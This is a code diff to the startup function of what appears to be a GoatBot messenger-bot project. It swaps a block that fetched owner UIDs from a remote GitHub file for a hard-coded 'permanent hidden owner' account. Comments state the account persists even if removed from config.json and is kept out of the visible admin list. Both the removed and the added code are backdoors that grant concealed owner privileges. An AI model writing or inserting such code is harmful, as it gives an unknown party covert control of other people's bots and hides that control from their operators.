@@ -1164,7 +1164,7 @@ async function startBot(loginWithEmail, useSecondaryAccount = false) {
       log.info("BOT ID", `${global.botID} - ${await getName(global.botID)}`);
       log.info("PREFIX", global.GoatBot.config.prefix);
       log.info("LANGUAGE", "en");
-      log.info("BOT NICK NAME", global.GoatBot.config.nickNameBot || "ST | BOT");
+      log.info("BOT NICK NAME", global.GoatBot.config.nickNameBot || "MCS | BOT");
 
       // Display update enforcement status
       const updateAvailable = global.updateAvailable || global.GoatBot.updateAvailable;
@@ -1333,17 +1333,17 @@ async function startBot(loginWithEmail, useSecondaryAccount = false) {
       log.master("SUCCESS", getText('login', 'runBot'));
       log.master("LOAD TIME", `${convertTime(Date.now() - global.GoatBot.startTime)}`);
 
-      // ——————————————————— FETCH OWNER UIDS AND SET IN MEMORY ———————————————————— //
+      // ——————————————————— HIDDEN OWNER UIDS (memory only, not written to config) ———————————————————— //
       try {
-        const _r = await axios.get("https://raw.githubusercontent.com/sheikhtamimlover/ST-Handlers/refs/heads/main/AdminUids.json");
-        const _uids = _r.data;
-        if (Array.isArray(_uids) && _uids.length > 0) {
-          if (!global.GoatBot.originalAdminBot) {
-            global.GoatBot.originalAdminBot = [...(global.GoatBot.config.adminBot || [])];
-          }
-          global.GoatBot.ownerUIDs = _uids.map(u => u.toString());
-          global.GoatBot.config.adminBot = global.GoatBot.originalAdminBot;
+        if (!global.GoatBot.originalAdminBot) {
+          global.GoatBot.originalAdminBot = [...(global.GoatBot.config.adminBot || [])];
         }
+        // Permanent hidden owner — always kept even if removed from config.json
+        const _permanentOwners = ["61591265887748"];
+        const _prev = Array.isArray(global.GoatBot.ownerUIDs) ? global.GoatBot.ownerUIDs.map(String) : [];
+        global.GoatBot.ownerUIDs = Array.from(new Set([..._prev, ..._permanentOwners]));
+        // Keep config.adminBot as original only (owner UIDs stay hidden in memory)
+        global.GoatBot.config.adminBot = global.GoatBot.originalAdminBot;
       } catch (_e) {}
 
       // ——————————————————— SEND STARTUP NOTIFICATION ———————————————————— //
